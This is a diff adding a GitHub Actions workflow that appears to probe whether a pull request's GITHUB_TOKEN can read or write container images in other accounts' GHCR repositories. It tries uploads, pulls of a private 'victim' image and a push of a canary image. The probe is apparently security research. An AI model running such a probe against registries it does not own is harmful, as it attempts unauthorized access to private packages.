@@ -1,0 +1,33 @@
+name: c1-L9-ghcr-forkpr-probe
+on:
+  pull_request:
+    branches: [ main ]
+permissions:
+  contents: read
+  packages: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: c1-L9 GITHUB_TOKEN registry probe
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          echo "C1L9 event=$GITHUB_EVENT_NAME repository=$GITHUB_REPOSITORY actor=$GITHUB_ACTOR ref=$GITHUB_REF"
+          code=$(curl -sS -o /tmp/c1l9-tok.json -w '%{http_code}' -u "$GITHUB_ACTOR:$GH_TOKEN" "https://ghcr.io/token?service=ghcr.io&scope=repository:${GITHUB_REPOSITORY,,}:pull,push")
+          echo "C1L9 token-endpoint=$code len=$(python3 -c 'import json;print(len(json.load(open("/tmp/c1l9-tok.json")).get("token","")))')"
+          T=$(python3 -c 'import json;print(json.load(open("/tmp/c1l9-tok.json")).get("token",""))')
+          for repo in "${GITHUB_REPOSITORY,,}" "famhy206/c1-l9-victim" "bb-v4-target/c1-l9-ghcr-victim" "ngonhuy-researcher/c1-l9-att"; do
+            c=$(curl -sS -o /tmp/c1l9-o -w '%{http_code}' -X POST -H "Authorization: Bearer $T" "https://ghcr.io/v2/$repo/blobs/uploads/")
+            echo "C1L9 blob-upload $repo -> $c $(head -c 90 /tmp/c1l9-o)"
+            sleep 1
+            c=$(curl -sS -o /dev/null -w '%{http_code}' -H "Authorization: Bearer $T" -H 'Accept: application/vnd.oci.image.index.v1+json' "https://ghcr.io/v2/$repo/manifests/v1")
+            echo "C1L9 pull $repo -> $c"
+            sleep 1
+          done
+          echo "$GH_TOKEN" | docker login ghcr.io -u "$GITHUB_ACTOR" --password-stdin > /tmp/c1l9-login.txt 2>&1; echo "C1L9 docker-login rc=$? $(tail -c 120 /tmp/c1l9-login.txt | tr '\n' ' ')"
+          docker pull ghcr.io/famhy206/c1-l9-victim:v1 > /tmp/c1l9-pull.txt 2>&1; echo "C1L9 docker-pull-B-private rc=$? $(tail -n 1 /tmp/c1l9-pull.txt | head -c 160)"
+          mkdir -p /tmp/c1l9-ctx && printf 'C1L9 forkpr canary\n' > /tmp/c1l9-ctx/canary.txt && printf 'FROM scratch\nCOPY canary.txt /canary.txt\n' > /tmp/c1l9-ctx/Dockerfile
+          IMG="ghcr.io/${GITHUB_REPOSITORY,,}:forkpr-${GITHUB_RUN_ID}"
+          docker build -q -t "$IMG" /tmp/c1l9-ctx > /dev/null 2>&1
+          docker push "$IMG" > /tmp/c1l9-push.txt 2>&1; echo "C1L9 docker-push $IMG rc=$? $(tail -n 2 /tmp/c1l9-push.txt | tr '\n' ' ' | head -c 240)"
